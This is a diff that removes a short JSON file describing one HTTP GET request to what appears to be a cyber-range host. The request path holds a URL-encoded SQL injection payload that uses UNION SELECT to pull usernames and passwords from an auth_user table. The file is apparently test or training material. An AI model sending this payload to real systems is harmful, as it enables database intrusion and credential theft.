@@ -1,6 +1,0 @@
-{
-  "headers": {},
-  "host": "w1.range.fsl.aps.or.kr",
-  "method": "GET",
-  "path": "/search/?q=x%27+UNION+SELECT+username%2Cpassword%2C3+FROM+auth_user--"
-}
